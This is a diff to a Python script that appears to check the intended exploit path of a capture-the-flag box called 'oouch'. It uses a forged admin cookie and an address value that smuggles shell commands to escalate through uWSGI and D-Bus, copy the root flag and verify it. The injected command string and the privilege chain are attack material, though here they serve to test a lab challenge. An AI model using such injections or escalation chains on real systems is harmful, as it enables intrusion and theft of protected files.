@@ -39,7 +39,7 @@ def forged_admin_cookie():
 def main():
     csrf_token, cookie = forged_admin_cookie()
     body = urlencode({"csrf_token": csrf_token, "textfield": "<script>blocked</script>"})
-    injected_address = "198.51.100.10; touch /var/lib/oouch/root-proof; #"
+    injected_address = "198.51.100.10; touch /var/lib/oouch/root-proof; cat /root/root.txt > /tmp/oouch-root-flag; #"
     values = {
         "SERVER_PROTOCOL": "HTTP/1.1",
         "PATH_INFO": "/contact",
@@ -77,7 +77,18 @@ def main():
         raise SystemExit("The privileged D-Bus service did not create its proof marker")
     if os.stat(marker).st_uid != 0:
         raise SystemExit("The proof marker is not owned by target UID 0")
+
+    root_flag_copy = "/tmp/oouch-root-flag"
+    if not os.path.isfile(root_flag_copy):
+        raise SystemExit("The privileged command did not copy the protected Root Flag")
+    if os.stat(root_flag_copy).st_uid != 0:
+        raise SystemExit("The copied Root Flag is not owned by target UID 0")
+    with open(root_flag_copy, "r") as handle:
+        root_flag = handle.read().strip()
+    if not __import__("re").fullmatch(r"TTP\\{[0-9a-f]{16}\\}", root_flag):
+        raise SystemExit("The privileged command did not retrieve a valid Root Flag")
     print("PASS: qtc-app -> uWSGI socket -> www-data contact handler -> private D-Bus -> target UID 0")
+    print("PASS: the same player-controlled path retrieved the protected Root Flag")
 
 
 if __name__ == "__main__":
